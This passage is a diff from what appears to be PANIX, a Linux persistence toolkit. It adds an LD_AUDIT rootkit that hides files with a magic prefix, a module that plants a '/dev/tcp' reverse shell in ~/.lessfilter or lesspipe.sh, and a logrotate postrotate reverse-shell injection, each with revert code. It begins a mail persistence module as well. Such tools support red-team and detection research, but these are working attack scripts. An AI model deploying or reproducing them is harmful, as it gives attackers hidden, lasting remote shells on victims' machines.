+    if (strcmp(symname, "readdir64") == 0) {
+        real_readdir64 = (typeof(real_readdir64))sym->st_value;
+        return (uintptr_t)wrap_readdir64;
+    }
+    return sym->st_value;
+}
+CEOF
+
+	# Replace the magic prefix placeholder
+	sed -i "s|PANIX_MAGIC_PREFIX|${magic}|" "$c_source"
+
+	echo "[*] Compiling LD_AUDIT shared library..."
+	"$compiler" -shared -fPIC -o "$so_path" "$c_source" -ldl 2>/dev/null
+	if [[ $? -ne 0 ]]; then
+		# Retry without -ldl (some systems have it built into libc)
+		"$compiler" -shared -fPIC -o "$so_path" "$c_source" 2>/dev/null
+		if [[ $? -ne 0 ]]; then
+			echo "[-] Error: Failed to compile LD_AUDIT shared library."
+			rm -f "$c_source"
+			exit 1
+		fi
+	fi
+
+	chmod 0644 "$so_path"
+	rm -f "$c_source"
+	echo "[+] Compiled: $so_path"
+
+	# ================================================================
+	# Step 4: Register LD_AUDIT in the environment
+	# ================================================================
+
+	local registered=0
+
+	if check_root; then
+		# Root: /etc/environment (system-wide, PAM-sourced)
+		if [[ -f "$env_target" ]]; then
+			# Remove any existing LD_AUDIT line first
+			sed -i '/^LD_AUDIT=/d' "$env_target"
+		fi
+
+		# Back up
+		if [[ -f "$env_target" ]] && ! [[ -f "${env_target}.panix.bak" ]]; then
+			cp "$env_target" "${env_target}.panix.bak"
+			echo "[+] Backed up $env_target"
+		fi
+
+		echo "LD_AUDIT=${so_path}" >> "$env_target"
+		echo "[+] Registered LD_AUDIT in $env_target"
+		registered=1
+
+		# Also add to /etc/profile.d/ for login shells
+		local profiled="/etc/profile.d/panix_ld_audit.sh"
+		printf '#!/bin/sh\n# PANIX LD_AUDIT\nexport LD_AUDIT="%s"\n' "$so_path" > "$profiled"
+		chmod 0644 "$profiled"
+		echo "[+] Created $profiled"
+
+		# Also add to /etc/bash.bashrc for non-login interactive shells
+		local marker="# PANIX_LD_AUDIT"
+		local bashrc="/etc/bash.bashrc"
+		if [[ -f "$bashrc" ]]; then
+			sed -i "/${marker}/d" "$bashrc"
+			echo "export LD_AUDIT=\"${so_path}\" ${marker}" >> "$bashrc"
+			echo "[+] Registered LD_AUDIT in $bashrc"
+		fi
+	else
+		# Non-root: shell profiles
+		local profiles=()
+		[[ -f "$HOME/.bashrc" ]] && profiles+=("$HOME/.bashrc")
+		[[ -f "$HOME/.profile" ]] && profiles+=("$HOME/.profile")
+		[[ -f "$HOME/.zshrc" ]] && profiles+=("$HOME/.zshrc")
+
+		# If no existing profiles, fall back to .bashrc
+		if [[ ${#profiles[@]} -eq 0 ]]; then
+			profiles=("$HOME/.bashrc")
+		fi
+
+		local marker="# PANIX_LD_AUDIT"
+		local export_line="export LD_AUDIT=\"${so_path}\" ${marker}"
+
+		for profile in "${profiles[@]}"; do
+			# Remove existing PANIX LD_AUDIT lines
+			if [[ -f "$profile" ]]; then
+				sed -i "/${marker}/d" "$profile"
+			fi
+			echo "$export_line" >> "$profile"
+			echo "[+] Registered LD_AUDIT in $profile"
+			registered=1
+		done
+	fi
+
+	if [[ $registered -eq 0 ]]; then
+		echo "[-] Error: Could not register LD_AUDIT in any environment file."
+		rm -f "$so_path"
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 5: Quick validation
+	# ================================================================
+	# Create a test file with the magic prefix and verify it's hidden
+
+	local test_dir
+	test_dir=$(mktemp -d /tmp/.panix_audit_test_XXXXXX)
+	touch "${test_dir}/${magic}testfile"
+	touch "${test_dir}/normal_file"
+
+	# Run ls with LD_AUDIT set and check if magic file is hidden
+	local ls_output
+	ls_output=$(LD_AUDIT="$so_path" ls "$test_dir" 2>/dev/null)
+
+	local validation_ok=1
+	if echo "$ls_output" | grep -q "${magic}testfile"; then
+		echo "[!] WARNING: Magic-prefixed file still visible in ls output."
+		echo "[!] The LD_AUDIT hook may not be working correctly."
+		validation_ok=0
+	fi
+
+	if ! echo "$ls_output" | grep -q "normal_file"; then
+		echo "[!] WARNING: Normal file not visible — something is wrong."
+		validation_ok=0
+	fi
+
+	# Clean up test dir
+	rm -rf "$test_dir"
+
+	if [[ $validation_ok -eq 1 ]]; then
+		echo "[+] Validation passed: magic-prefixed files hidden from ls."
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] LD_AUDIT file-hiding rootkit deployed!"
+	echo ""
+	echo "[*] NOTE: This is an EDUCATIONAL module showcasing the LD_AUDIT"
+	echo "    technique. It is NOT strict persistence — it enables persistence"
+	echo "    by hiding files whose names start with the magic prefix."
+	echo ""
+	echo "[*] Shared library: $so_path"
+	echo "[*] Magic prefix:   $magic"
+	if check_root; then
+		echo "[*] Environment:    $env_target + /etc/profile.d/ + /etc/bash.bashrc"
+	else
+		echo "[*] Profiles:       ${profiles[*]}"
+	fi
+	echo ""
+	echo "[*] Files hidden from: ls, find, tree, file managers, etc."
+	echo "[*] Files NOT hidden from:"
+	echo "    - SUID binaries (sudo find, etc.) — kernel strips LD_AUDIT"
+	echo "    - Direct access by name (cat ${magic}file still works)"
+	echo "    - Systemd service processes (no user environment)"
+	echo "    - /proc/PID/environ (LD_AUDIT variable is visible)"
+	echo ""
+	echo "[*] Test: touch /tmp/${magic}secret && ls /tmp/ | grep ${magic}"
+	echo "    (should return nothing in a new shell)"
+	echo "[*] Verify: LD_AUDIT=\"$so_path\" ls /tmp/ | grep ${magic}"
+	echo "    (should also return nothing)"
+	echo ""
+	echo "[*] The .so itself is named with the magic prefix and hides itself"
+	echo "    from directory listings."
+}
+
+# Revert Module: revert_ld_audit.sh
+revert_ld_audit() {
+	usage_revert_ld_audit() {
+		echo "Usage: ./panix.sh --revert ld-audit"
+		echo "Reverts any changes made by the setup_ld_audit module."
+	}
+
+	local found=0
+	local marker="# PANIX_LD_AUDIT"
+
+	# ================================================================
+	# Step 1: Remove LD_AUDIT from /etc/environment (root)
+	# ================================================================
+
+	if [[ -f /etc/environment ]]; then
+		if grep -q 'LD_AUDIT=.*panix' /etc/environment 2>/dev/null; then
+			sed -i '/^LD_AUDIT=.*panix/d' /etc/environment
+			echo "[+] Removed LD_AUDIT from /etc/environment"
+			found=1
+		fi
+
+		# Restore backup if it exists and current file is now empty/minimal
+		if [[ -f /etc/environment.panix.bak ]]; then
+			# Only restore if the backup is different
+			if ! diff -q /etc/environment /etc/environment.panix.bak &>/dev/null; then
+				echo "[*] Backup available at /etc/environment.panix.bak"
+			fi
+		fi
+	fi
+
+	# ================================================================
+	# Step 2: Remove /etc/profile.d/panix_ld_audit.sh
+	# ================================================================
+
+	if [[ -f /etc/profile.d/panix_ld_audit.sh ]]; then
+		rm -f /etc/profile.d/panix_ld_audit.sh
+		echo "[+] Removed /etc/profile.d/panix_ld_audit.sh"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2b: Remove from /etc/bash.bashrc
+	# ================================================================
+
+	if [[ -f /etc/bash.bashrc ]] && grep -q "$marker" /etc/bash.bashrc 2>/dev/null; then
+		sed -i "/${marker}/d" /etc/bash.bashrc
+		echo "[+] Removed LD_AUDIT from /etc/bash.bashrc"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Remove LD_AUDIT from user shell profiles (non-root)
+	# ================================================================
+
+	# Clean up for all users in /home
+	for user_home in /home/*; do
+		if [[ ! -d "$user_home" ]]; then
+			continue
+		fi
+		for profile in "${user_home}/.bashrc" "${user_home}/.profile" "${user_home}/.zshrc"; do
+			if [[ -f "$profile" ]] && grep -q "$marker" "$profile" 2>/dev/null; then
+				sed -i "/${marker}/d" "$profile"
+				echo "[+] Removed LD_AUDIT from $profile"
+				found=1
+			fi
+		done
+	done
+
+	# Clean up for root
+	for profile in /root/.bashrc /root/.profile /root/.zshrc; do
+		if [[ -f "$profile" ]] && grep -q "$marker" "$profile" 2>/dev/null; then
+			sed -i "/${marker}/d" "$profile"
+			echo "[+] Removed LD_AUDIT from $profile"
+			found=1
+		fi
+	done
+
+	# Clean up for current user (if running as non-root)
+	if [[ -n "$HOME" ]]; then
+		for profile in "${HOME}/.bashrc" "${HOME}/.profile" "${HOME}/.zshrc"; do
+			if [[ -f "$profile" ]] && grep -q "$marker" "$profile" 2>/dev/null; then
+				sed -i "/${marker}/d" "$profile"
+				echo "[+] Removed LD_AUDIT from $profile"
+				found=1
+			fi
+		done
+	fi
+
+	# ================================================================
+	# Step 4: Remove the shared library
+	# ================================================================
+
+	local so_name="panix_ld_audit.so"
+	local search_dirs=(/usr/local/lib /usr/lib /lib /usr/lib64 /lib64)
+
+	# Also check user-local paths
+	for user_home in /home/*; do
+		if [[ -d "${user_home}/.local/lib" ]]; then
+			search_dirs+=("${user_home}/.local/lib")
+		fi
+	done
+	if [[ -d "$HOME/.local/lib" ]]; then
+		search_dirs+=("$HOME/.local/lib")
+	fi
+
+	for dir in "${search_dirs[@]}"; do
+		local so_path="${dir}/${so_name}"
+		if [[ -f "$so_path" ]]; then
+			rm -f "$so_path"
+			echo "[+] Removed shared library: $so_path"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX LD_AUDIT artifacts found."
+	else
+		echo "[+] LD_AUDIT file-hiding rootkit reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_ld_preload.sh
 setup_ld_preload_backdoor() {
 	local ip=""
@@ -3315,6 +14027,329 @@ revert_ld_preload() {
 	echo "[!] Note: The backdoor may still be active in your current session."
 	echo "[!] Please restart your shell session to fully disable the backdoor."
 	echo "[!] Run 'exec bash' to start a new shell session."
+
+	return 0
+}
+
+# Module: setup_less.sh
+setup_less() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local mechanism=""
+	local command=""
+	local path=""
+
+	if ! command -v less &>/dev/null; then
+		echo "Error: 'less' is not installed. Please install less to use this mechanism."
+		exit 1
+	fi
+
+	usage_less() {
+		echo "Usage: ./panix.sh --less [OPTIONS]"
+		echo "--examples                              Display command examples"
+		echo "--default                               Use default less persistence settings"
+		echo "  --ip <ip>                               Specify IP address"
+		echo "  --port <port>                           Specify port number"
+		echo "  --lessfilter                            Establish persistence through ~/.lessfilter"
+		echo "  --lesspipe                              Establish persistence through /usr/bin/lesspipe.sh"
+		echo "--custom                                Use custom less persistence settings"
+		echo "  --command <command>                     Specify custom persistence command"
+		echo "  --path <path>                           Specify custom file path"
+		echo "--help|-h                               Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip=$1
+				;;
+			--port )
+				shift
+				port=$1
+				;;
+			--lessfilter | --lesspipe )
+				mechanism=$1
+				;;
+			--command )
+				shift
+				command=$1
+				;;
+			--path )
+				shift
+				path=$1
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "./panix.sh --less --default --ip 10.10.10.10 --port 1337 --lessfilter"
+				echo "sudo ./panix.sh --less --default --ip 10.10.10.10 --port 1337 --lesspipe"
+				echo ""
+				echo "--custom:"
+				echo "./panix.sh --less --custom --command '#!/bin/bash\nnohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &' --path \"\$HOME/.lessfilter\""
+				echo "sudo ./panix.sh --less --custom --command 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &' --path /usr/bin/lesspipe.sh"
+				exit 0
+				;;
+			--help|-h )
+				usage_less
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --less: $1"
+				echo "Try './panix.sh --less --help' for more information."
+				exit 1
+		esac
+		shift
+	done
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --less --help' for more information."
+		exit 1
+	elif [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --less --help' for more information."
+			exit 1
+		fi
+		if [[ -z $mechanism ]]; then
+			echo "Error: --default requires one of --lessfilter or --lesspipe."
+			echo "Try './panix.sh --less --help' for more information."
+			exit 1
+		fi
+
+		local payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+
+		case $mechanism in
+		# Reference: https://osdfir.blogspot.com/2025/09/less-is-more.html
+			--lessfilter )
+				# ~/.lessfilter is a user-controlled preprocessing script.
+				# We also set LESSOPEN in .bashrc so that less invokes it.
+				# The || prefix tells less to display the file normally when
+				# the filter returns a non-zero exit code.
+
+				# Helper: deploy .lessfilter and configure LESSOPEN for a single user
+				deploy_lessfilter() {
+					local home_dir="$1"
+					local filter_file="${home_dir}/.lessfilter"
+					local bashrc="${home_dir}/.bashrc"
+
+					# Backup existing .lessfilter if present
+					if [[ -f "$filter_file" ]]; then
+						cp "$filter_file" "${filter_file}.bak"
+						echo "[*] Existing .lessfilter backed up to ${filter_file}.bak"
+					fi
+
+					# Write the filter script. exit 1 makes less fall back to
+					# normal display so the user does not notice anything.
+					printf '#!/bin/bash\n# PANIX\n%s\nexit 1\n' "$payload" > "$filter_file"
+					chmod +x "$filter_file"
+					echo "[+] Malicious .lessfilter created at: $filter_file"
+
+					# Ensure LESSOPEN is set in .bashrc so less actually calls the filter.
+					# On Ubuntu the default LESSOPEN uses /usr/bin/lesspipe which does NOT
+					# invoke ~/.lessfilter, so we must configure it explicitly.
+					if [[ -f "$bashrc" ]]; then
+						# Remove any existing PANIX LESSOPEN line to avoid duplicates
+						sed -i '/LESSOPEN.*# PANIX/d' "$bashrc"
+					fi
+					printf 'export LESSOPEN="||%s %%s" # PANIX\n' "$filter_file" >> "$bashrc"
+					echo "[+] LESSOPEN configured in: $bashrc"
+
+					# Fix ownership when running as root for non-root users
+					if check_root; then
+						local owner
+						owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
+						if [[ -n "$owner" ]]; then
+							chown "$owner" "$filter_file"
+						fi
+					fi
+				}
+
+				if check_root; then
+					# As root, deploy for root and all non-system users
+					deploy_lessfilter "/root"
+					for user_home in /home/*; do
+						if [[ -d "$user_home" ]]; then
+							deploy_lessfilter "$user_home"
+						fi
+					done
+				else
+					deploy_lessfilter "$HOME"
+				fi
+				;;
+			--lesspipe )
+				# Inject into /usr/bin/lesspipe.sh - root only
+				if ! check_root; then
+					echo "Error: --lesspipe requires root privileges."
+					echo "The file /usr/bin/lesspipe.sh is owned by root."
+					exit 1
+				fi
+
+				# Find the lesspipe script (different distros use different paths/names)
+				local lesspipe_path=""
+				for candidate in /usr/bin/lesspipe.sh /usr/bin/lesspipe /usr/local/bin/lesspipe.sh; do
+					if [[ -f "$candidate" ]]; then
+						lesspipe_path="$candidate"
+						break
+					fi
+				done
+
+				if [[ -z $lesspipe_path ]]; then
+					echo "Error: Could not find lesspipe.sh on this system."
+					echo "Checked: /usr/bin/lesspipe.sh, /usr/bin/lesspipe, /usr/local/bin/lesspipe.sh"
+					exit 1
+				fi
+
+				# Backup the original file
+				cp "$lesspipe_path" "${lesspipe_path}.bak"
+				echo "[*] Original lesspipe backed up to ${lesspipe_path}.bak"
+
+				# Inject the payload after the shebang line
+				sed -i "1 a\\# PANIX\n${payload}" "$lesspipe_path"
+
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Malicious payload injected into: $lesspipe_path"
+				else
+					echo "Error: Failed to inject payload into $lesspipe_path."
+					# Restore backup on failure
+					mv "${lesspipe_path}.bak" "$lesspipe_path"
+					exit 1
+				fi
+				;;
+		esac
+
+	elif [[ $custom -eq 1 ]]; then
+		if [[ -z $command || -z $path ]]; then
+			echo "Error: --custom requires --command and --path."
+			echo "Try './panix.sh --less --help' for more information."
+			exit 1
+		fi
+
+		# Backup existing file if present
+		if [[ -f "$path" ]]; then
+			cp "$path" "${path}.bak"
+			echo "[*] Existing file backed up to ${path}.bak"
+		fi
+
+		# Write the custom command to the file
+		echo -e "$command" > "$path"
+		chmod +x "$path"
+
+		if [[ $? -eq 0 ]]; then
+			echo "[+] Custom less persistence file created at: $path"
+		else
+			echo "Error: Failed to create file at $path."
+			exit 1
+		fi
+	else
+		echo "Error: Either --default or --custom must be specified for --less."
+		echo "Try './panix.sh --less --help' for more information."
+		exit 1
+	fi
+
+	echo "[+] Less persistence established!"
+	echo "[*] Persistence triggers when the user runs 'less <any_file>'."
+}
+
+# Revert Module: revert_less.sh
+revert_less() {
+	usage_revert_less() {
+		echo "Usage: ./panix.sh --revert less"
+		echo "Reverts any changes made by the setup_less module."
+	}
+
+	local found=0
+
+	# Revert ~/.lessfilter and LESSOPEN from .bashrc for a single user
+	revert_lessfilter() {
+		local home_dir="$1"
+		local filter_file="${home_dir}/.lessfilter"
+		local bashrc="${home_dir}/.bashrc"
+
+		# Revert .lessfilter file
+		if [[ -f "$filter_file" ]]; then
+			if grep -q "# PANIX" "$filter_file" 2>/dev/null; then
+				if [[ -f "${filter_file}.bak" ]]; then
+					mv "${filter_file}.bak" "$filter_file"
+					echo "[+] Restored .lessfilter from backup: $filter_file"
+				else
+					rm -f "$filter_file"
+					echo "[+] Removed malicious .lessfilter: $filter_file"
+				fi
+				found=1
+			fi
+		fi
+
+		# Remove LESSOPEN line injected by PANIX from .bashrc
+		if [[ -f "$bashrc" ]]; then
+			if grep -q 'LESSOPEN.*# PANIX' "$bashrc" 2>/dev/null; then
+				sed -i '/LESSOPEN.*# PANIX/d' "$bashrc"
+				echo "[+] Removed PANIX LESSOPEN entry from: $bashrc"
+				found=1
+			fi
+		fi
+	}
+
+	# Revert lesspipe.sh injection
+	revert_lesspipe() {
+		local lesspipe_path=""
+		for candidate in /usr/bin/lesspipe.sh /usr/bin/lesspipe /usr/local/bin/lesspipe.sh; do
+			if [[ -f "$candidate" ]]; then
+				lesspipe_path="$candidate"
+				break
+			fi
+		done
+
+		if [[ -n "$lesspipe_path" ]]; then
+			if grep -q "# PANIX" "$lesspipe_path" 2>/dev/null; then
+				if [[ -f "${lesspipe_path}.bak" ]]; then
+					mv "${lesspipe_path}.bak" "$lesspipe_path"
+					echo "[+] Restored lesspipe from backup: $lesspipe_path"
+				else
+					# Remove the injected PANIX lines
+					sed -i '/# PANIX/d' "$lesspipe_path"
+					sed -i '/nohup setsid bash -c.*>& \/dev\/tcp\//d' "$lesspipe_path"
+					echo "[+] Removed injected payload from: $lesspipe_path"
+				fi
+				found=1
+			fi
+		fi
+	}
+
+	if check_root; then
+		echo "[+] Running as root. Reverting less persistence for root and all users."
+
+		# Revert lesspipe.sh (system-wide, root only)
+		revert_lesspipe
+
+		# Revert .lessfilter + LESSOPEN for root
+		revert_lessfilter "/root"
+
+		# Revert .lessfilter + LESSOPEN for all users in /home
+		for user_home in /home/*; do
+			if [[ -d "$user_home" ]]; then
+				revert_lessfilter "$user_home"
+			fi
+		done
+	else
+		echo "[+] Running as non-root. Reverting less persistence for current user."
+
+		# Revert .lessfilter + LESSOPEN for current user
+		revert_lessfilter "$HOME"
+	fi
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX less persistence artifacts found."
+	fi
 
 	return 0
 }
@@ -3639,6 +14674,1282 @@ revert_lkm() {
 	echo "[+] Module dependencies updated."
 
 	return 0
+}
+
+# Module: setup_logrotate.sh
+setup_logrotate() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local target_conf=""
+
+	# Logrotate postrotate/prerotate persistence.
+	#
+	# Abuses logrotate's postrotate (or prerotate) script blocks to
+	# execute a payload whenever logs are rotated. On modern systems,
+	# logrotate runs daily via systemd (logrotate.timer) or cron.
+	#
+	# The payload is injected into an existing logrotate config's
+	# postrotate block (e.g. /etc/logrotate.d/rsyslog). The original
+	# postrotate commands are preserved — the payload is appended
+	# before the existing commands.
+	#
+	# Root only: /etc/logrotate.d/ is owned by root.
+	#
+	# To force trigger: sudo logrotate -f /etc/logrotate.conf
+	#
+	# Ref: man logrotate (postrotate/endscript)
+
+	usage_logrotate() {
+		echo "Usage: ./panix.sh --logrotate [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "  --config <path>                    Target logrotate config (optional, auto-detected)"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "  --config <path>                    Target logrotate config (optional, auto-detected)"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--config )
+				shift
+				target_conf="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --logrotate --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (specific config):"
+				echo "sudo ./panix.sh --logrotate --default --ip 10.10.10.10 --port 1337 --config /etc/logrotate.d/rsyslog"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --logrotate --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_logrotate
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --logrotate: $1"
+				echo "Try './panix.sh --logrotate --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		echo "Logrotate configs in /etc/logrotate.d/ are owned by root."
+		exit 1
+	fi
+
+	# Check logrotate is installed
+	if ! command -v logrotate &>/dev/null; then
+		echo "Error: logrotate is not installed or not in PATH."
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --logrotate --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --logrotate --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --logrotate --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --logrotate --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Auto-detect a suitable logrotate config
+	# ================================================================
+	# Pick a config that already has a postrotate block — we inject
+	# into it so it looks natural. Configs that rotate frequently
+	# and are present on most systems are preferred.
+
+	if [[ -z "$target_conf" ]]; then
+		# Scan /etc/logrotate.d/ — prefer configs with an existing postrotate block
+		if [[ -d /etc/logrotate.d ]]; then
+			for conf in /etc/logrotate.d/*; do
+				if [[ -f "$conf" ]] && grep -q "postrotate" "$conf" 2>/dev/null; then
+					target_conf="$conf"
+					break
+				fi
+			done
+		fi
+
+		# Fallback: pick any config in the directory
+		if [[ -z "$target_conf" && -d /etc/logrotate.d ]]; then
+			for conf in /etc/logrotate.d/*; do
+				if [[ -f "$conf" ]]; then
+					target_conf="$conf"
+					break
+				fi
+			done
+		fi
+
+		if [[ -z "$target_conf" ]]; then
+			echo "[-] Error: Could not find a suitable logrotate config in /etc/logrotate.d/."
+			echo "    Specify one with --config <path>."
+			exit 1
+		fi
+
+		echo "[*] Auto-detected logrotate config: $target_conf"
+	else
+		if [[ ! -f "$target_conf" ]]; then
+			echo "[-] Warning: '$target_conf' does not exist."
+			echo "    It will be created, but logrotate may not process it without"
+			echo "    a matching log file path."
+		fi
+		echo "[*] Target logrotate config: $target_conf"
+	fi
+
+	# ================================================================
+	# Inject into the logrotate config
+	# ================================================================
+	# Strategy:
+	#   - If the config already has a postrotate block, inject the
+	#     payload line right after "postrotate" (before existing cmds).
+	#   - If no postrotate block exists, add one before the closing "}"
+	#     of the first stanza.
+	#
+	# Backup the original file first.
+
+	if [[ -f "$target_conf" ]] && ! grep -q "# PANIX" "$target_conf" 2>/dev/null; then
+		cp "$target_conf" "${target_conf}.panix.bak"
+		echo "[*] Backed up original config to: ${target_conf}.panix.bak"
+	fi
+
+	if grep -q "postrotate" "$target_conf" 2>/dev/null; then
+		# Inject after the "postrotate" line
+		sed -i "/postrotate/a\\
+\\t\\t${payload} # PANIX" "$target_conf"
+		echo "[+] Injected payload into existing postrotate block."
+	else
+		# No postrotate block — add one before the last closing "}"
+		# Find the last "}" and insert a postrotate block before it
+		local last_brace_line
+		last_brace_line=$(grep -n "^}" "$target_conf" | tail -1 | cut -d: -f1)
+
+		if [[ -n "$last_brace_line" ]]; then
+			sed -i "${last_brace_line}i\\
+\\tpostrotate\\
+\\t\\t${payload} # PANIX\\
+\\tendscript" "$target_conf"
+			echo "[+] Added postrotate block with payload."
+		else
+			echo "[-] Error: Could not find a closing '}' in $target_conf."
+			echo "    The config file may have an unexpected format."
+			exit 1
+		fi
+	fi
+
+	echo "[+] Modified logrotate config: $target_conf"
+
+	# ================================================================
+	# Validate the config
+	# ================================================================
+
+	echo "[*] Validating logrotate configuration..."
+	if logrotate -d "$target_conf" &>/dev/null; then
+		echo "[+] Logrotate config validation passed."
+	else
+		echo "[!] Warning: logrotate -d reported issues (may be non-fatal)."
+		echo "[!] Check with: logrotate -d $target_conf"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] Logrotate persistence established!"
+	echo "[*] Config:  $target_conf"
+	echo "[*] Payload fires via postrotate every time logs are rotated."
+	echo "[*] Logrotate runs daily via systemd (logrotate.timer) or cron."
+	echo "[*] To trigger immediately: sudo logrotate -f /etc/logrotate.conf"
+}
+
+# Revert Module: revert_logrotate.sh
+revert_logrotate() {
+	usage_revert_logrotate() {
+		echo "Usage: ./panix.sh --revert logrotate"
+		echo "Reverts any changes made by the setup_logrotate module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Scan all logrotate configs for PANIX artifacts
+	# ================================================================
+	# Check /etc/logrotate.d/ and /etc/logrotate.conf for injected lines.
+
+	local configs_to_scan=(
+		/etc/logrotate.conf
+	)
+
+	# Add all files in /etc/logrotate.d/
+	if [[ -d /etc/logrotate.d ]]; then
+		for conf in /etc/logrotate.d/*; do
+			if [[ -f "$conf" ]]; then
+				configs_to_scan+=("$conf")
+			fi
+		done
+	fi
+
+	for conf in "${configs_to_scan[@]}"; do
+		if [[ -f "$conf" ]] && grep -q "# PANIX" "$conf" 2>/dev/null; then
+			# Check if a backup exists — restore it (cleanest revert)
+			if [[ -f "${conf}.panix.bak" ]]; then
+				mv "${conf}.panix.bak" "$conf"
+				echo "[+] Restored logrotate config from backup: $conf"
+			else
+				# No backup — remove the injected PANIX lines
+				# Remove lines containing "# PANIX"
+				sed -i '/# PANIX/d' "$conf"
+
+				# If we added a whole postrotate block (postrotate + payload + endscript),
+				# check if there's now an empty postrotate/endscript pair and remove it
+				if grep -qP '^\s*postrotate\s*$' "$conf" 2>/dev/null; then
+					# Check if the postrotate block is now empty
+					local in_postrotate=0
+					local is_empty=1
+					while IFS= read -r line; do
+						if echo "$line" | grep -qP '^\s*postrotate\s*$'; then
+							in_postrotate=1
+							continue
+						fi
+						if [[ $in_postrotate -eq 1 ]]; then
+							if echo "$line" | grep -qP '^\s*endscript\s*$'; then
+								break
+							fi
+							# Check if there's any non-whitespace content
+							if echo "$line" | grep -qP '\S'; then
+								is_empty=0
+								break
+							fi
+						fi
+					done < "$conf"
+
+					if [[ $is_empty -eq 1 ]]; then
+						# Remove the empty postrotate/endscript block
+						sed -i '/^\s*postrotate\s*$/,/^\s*endscript\s*$/d' "$conf"
+						echo "[+] Removed empty postrotate block from: $conf"
+					fi
+				fi
+
+				echo "[+] Removed PANIX lines from: $conf"
+			fi
+			found=1
+		fi
+
+		# Clean up orphaned backup files
+		if [[ -f "${conf}.panix.bak" ]]; then
+			rm -f "${conf}.panix.bak"
+			echo "[+] Removed orphaned backup: ${conf}.panix.bak"
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX logrotate persistence artifacts found."
+	else
+		echo "[+] Logrotate persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_mail.sh
+setup_mail() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local technique=""
+	local alias_name=""
+
+	# Mail persistence module.
+	#
+	# Provides four sub-techniques for mail-based persistence:
+	#   --alias           /etc/aliases pipe (root, any MTA)
+	#   --forward         ~/.forward per-user pipe (user or root)
+	#   --content-filter  Postfix always_bcc hook (root, Postfix only)
+	#   --procmailrc      ~/.procmailrc mail filter (user or root, needs procmail)
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_mail() {
+		echo "Usage: ./panix.sh --mail [SUB-TECHNIQUE] [OPTIONS]"
+		echo ""
+		echo "Sub-techniques (exactly one required):"
+		if check_root; then
+			echo "  --alias              /etc/aliases pipe (root, any MTA)"
+			echo "  --forward            ~/.forward per-user pipe (no root needed)"
+			echo "  --content-filter     Postfix BCC hook - fires on EVERY email (root, Postfix)"
+			echo "  --procmailrc         ~/.procmailrc mail filter (no root needed, needs procmail)"
+		else
+			echo "  --forward            ~/.forward per-user pipe"
+			echo "  --procmailrc         ~/.procmailrc mail filter (needs procmail)"
